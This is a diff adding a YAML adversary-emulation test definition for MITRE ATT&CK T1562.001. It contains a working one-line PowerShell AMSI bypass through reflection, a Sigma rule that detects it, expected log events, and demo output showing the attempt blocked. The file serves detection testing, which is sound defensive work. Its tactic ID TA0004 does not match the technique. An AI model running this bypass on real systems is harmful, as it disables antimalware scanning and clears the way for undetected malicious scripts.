@@ -1,0 +1,26 @@
+id: T1562.001
+name: AMSI Bypass via Reflection
+tactic: advanced_bypass
+platform: windows
+risk_level: High
+description: 'Atomic Red Team test: AMSI Bypass via Reflection. MITRE ATT&CK T1562.001 - Advanced Bypass Tests.'
+mitre_attack:
+  tactic: Advanced Bypass Tests
+  tactic_id: TA0004
+  technique: AMSI Bypass via Reflection
+  subtechnique: '001'
+atomic_tests:
+- name: AMSI Bypass via Reflection
+  command: powershell -ep bypass -c "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+  cleanup: null
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: AMSI Bypass via Reflection\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains:\
+    \ 'AmsiUtils'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for AMSI Bypass via Reflection
+demo_output: ERROR (Blocked by MDE) - AMSI bypass via reflection detected and blocked
